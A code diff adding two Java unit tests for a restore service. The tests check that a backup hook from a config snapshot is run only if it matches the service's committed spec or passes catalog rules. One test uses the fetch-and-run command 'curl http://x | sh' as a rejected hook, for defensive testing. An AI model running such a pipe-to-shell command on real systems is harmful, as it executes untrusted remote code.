@@ -890,6 +890,44 @@ class RestoreServiceTest {
     }
 
     @Test
+    void snapshotHookNotInCurrentSpecMustPassCatalogHookRules() {
+        // M3: hook iz app.yml snimke koji servis danas nema prolazi pravila hookova kataloga prije ikakve promjene
+        ServiceSpec s = spec();
+        ServiceSpec bad = new ServiceSpec(s.name(), s.node(), null, s.domain(), s.expose(), null,
+                new ServiceSpec.Backup("app-stop", null, null, null, null,
+                        List.of("curl http://x | sh")), null);
+        edge.seed(WORK + "/config/app.yml", RepoYaml.write(bad));
+
+        String id = service().start("alfa", TS, "all", "copy", "edge", null, "ana");
+        Job job = jobs.get(id).orElseThrow();
+        assertTrue(job.await(Duration.ofSeconds(30)), "posao nije završio");
+
+        assertEquals(Job.FAILED, job.snapshot().status(), job.snapshot().log());
+        assertTrue(job.snapshot().log().contains("curl http://x | sh"), job.snapshot().log());
+        assertFalse(any("curl http://x"), "hook se ne izvodi");
+        assertFalse(any("rsync"), "ništa se ne mijenja");
+    }
+
+    @Test
+    void snapshotHookEqualToCurrentSpecHookIsTrusted() throws Exception {
+        // hook koji servis već ima u gitu (admin ga je spremio) ne prolazi pravila kataloga
+        ServiceSpec s = spec();
+        ServiceSpec own = new ServiceSpec(s.name(), s.node(), null, s.domain(), s.expose(), null,
+                new ServiceSpec.Backup("app-stop", null, null, null, null,
+                        List.of("echo gotovo > /tmp/x")), null);
+        remoteCommit(Map.of("services/alfa/app.yml", RepoYaml.write(own)));
+        store.fetchAndFastForward();
+        edge.seed(WORK + "/config/app.yml", RepoYaml.write(own));
+
+        String id = service().start("alfa", TS, "all", "copy", "edge", null, "ana");
+        Job job = jobs.get(id).orElseThrow();
+        assertTrue(job.await(Duration.ofSeconds(30)), "posao nije završio");
+
+        assertEquals(Job.OK, job.snapshot().status(), job.snapshot().log());
+        assertTrue(any("echo gotovo"), commands().toString());
+    }
+
+    @Test
     void failedPostHookFailsRestoreAfterDataIsBack() throws Exception {
         remoteCommit(Map.of("services/alfa/app.yml", RepoYaml.write(specWithHooks())));
         store.fetchAndFastForward();
